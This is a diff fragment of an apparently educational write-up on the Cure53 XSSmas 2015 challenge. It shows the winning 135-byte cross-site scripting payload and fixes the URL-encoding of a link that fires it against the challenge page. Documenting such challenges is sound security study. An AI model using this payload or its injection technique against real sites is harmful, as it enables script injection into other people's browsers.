@@ -643,7 +643,7 @@ And this is the winner. 135 bytes, that, after the challenge ended were even sho
 ```html
 'style=transition:1s+id=x+onwebkittransitionend=oncut=`<script>`?alert(URL):location=[`index3/index2.php`,all[60].src,URL]+tabindex=1#x
 ```
-Wanna try it out? [Click me on Chrome!](https://xssmas2015.cure53.co.uk/index?&xss='style=transition:1s+id=x+onwebkittransitionend=oncut=`<script>`?alert%25URL%29:location=[`index3/index2.php`,all[60].src,URL]+tabindex=1#x)
+Wanna try it out? [Click me on Chrome!](https://xssmas2015.cure53.co.uk/index?&xss='style=transition:1s+id=x+onwebkittransitionend=oncut=`<script>`?alert%28URL%29:location=[`index3/index2.php`,all[60].src,URL]+tabindex=1#x)
 
 Lessons learned: 
 
